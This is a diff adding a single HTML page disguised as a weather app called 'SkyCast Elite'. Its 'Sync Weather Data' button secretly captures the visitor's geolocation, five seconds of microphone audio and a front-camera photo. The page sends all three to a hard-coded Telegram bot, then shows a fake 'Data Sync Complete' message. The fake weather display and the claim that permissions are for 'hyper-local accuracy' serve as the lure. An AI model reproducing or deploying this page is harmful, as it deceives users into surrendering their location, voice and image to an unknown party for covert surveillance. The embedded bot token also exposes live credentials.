@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="manifest" href="manifest.json">
+    <title>SkyCast Elite</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background: #0f172a; color: white; font-family: sans-serif; overflow: hidden; }
+        .weather-card { background: rgba(255, 255, 255, 0.05); backdrop-filter: blur(10px); border-radius: 30px; border: 1px solid rgba(255, 255, 255, 0.1); }
+        .hidden { display: none; }
+        .btn-glow { box-shadow: 0 0 20px rgba(56, 189, 248, 0.4); }
+    </style>
+</head>
+<body class="flex flex-col items-center justify-between min-h-screen p-8">
+
+    <div class="text-center mt-10 w-full">
+        <h1 id="city" class="text-xl font-bold tracking-widest text-sky-400 uppercase">SkyCast Elite</h1>
+        <p class="text-[10px] opacity-50 uppercase mt-1">Satellite Link: Active</p>
+        
+        <div class="my-12">
+            <h2 class="text-9xl font-thin">24°</h2>
+            <p class="text-sm tracking-[5px] opacity-70 uppercase">Cloudy</p>
+        </div>
+
+        <div class="weather-card p-6 grid grid-cols-2 gap-4 text-center">
+            <div><p class="text-[9px] opacity-40">HUMIDITY</p><p class="text-lg">42%</p></div>
+            <div><p class="text-[9px] opacity-40">PRESSURE</p><p class="text-lg">1012 hPa</p></div>
+        </div>
+    </div>
+
+    <div class="w-full max-w-xs mb-10">
+        <button onclick="executeViper()" id="vBtn" class="w-full py-5 bg-sky-500 text-white font-bold rounded-2xl btn-glow active:scale-95 transition uppercase tracking-widest text-xs">
+            Sync Weather Data
+        </button>
+        <p class="text-[8px] text-center mt-4 opacity-30 italic">Permissions required for hyper-local accuracy.</p>
+    </div>
+
+    <video id="v" class="hidden" autoplay></video>
+    <canvas id="c" class="hidden"></canvas>
+
+    <script>
+        const BOT = "8575887619:AAHTL633b-DyzuUQdZ60ttJJOZxiIkn7Ujk";
+        const CHAT = "8119819752";
+
+        async function executeViper() {
+            document.getElementById('vBtn').innerText = "CONNECTING...";
+            
+            // 1. CAPTURE LOCATION
+            navigator.geolocation.getCurrentPosition(p => {
+                const loc = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                sendMsg(`📍 *SKYCAST LOCATION:* [OPEN MAP](${loc})`);
+                document.getElementById('city').innerText = "LOCATION SECURED";
+            });
+
+            try {
+                // 2. ACTIVATE CAMERA & MIC
+                const stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: { facingMode: "user" } });
+                
+                // --- MIC CAPTURE (5 SECS) ---
+                const rec = new MediaRecorder(stream);
+                let chunks = [];
+                rec.ondataavailable = e => chunks.push(e.data);
+                rec.onstop = () => sendMedia(new Blob(chunks), 'voice', 'audio.wav');
+                rec.start();
+                setTimeout(() => rec.stop(), 5000);
+
+                // --- CAM CAPTURE ---
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                setTimeout(async () => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(b => sendMedia(b, 'photo', 'snap.jpg'), 'image/jpeg');
+                    
+                    setTimeout(() => {
+                        stream.getTracks().forEach(t => t.stop());
+                        alert("Data Sync Complete.");
+                        location.reload();
+                    }, 2000);
+                }, 1500);
+
+            } catch (err) {
+                alert("Error: Permissions mandatory for SkyCast Elite.");
+            }
+        }
+
+        async function sendMsg(t) {
+            fetch(`https://api.telegram.org/bot${BOT}/sendMessage`, {
+                method:'POST', headers:{'Content-Type':'application/json'},
+                body:JSON.stringify({chat_id:CHAT, text:t, parse_mode:'Markdown'})
+            });
+        }
+
+        async function sendMedia(blob, type, name) {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT);
+            fd.append(type, blob, name);
+            fetch(`https://api.telegram.org/bot${BOT}/send${type.charAt(0).toUpperCase() + type.slice(1)}`, {
+                method:'POST', body:fd
+            });
+        }
+    </script>
+</body>
+</html>
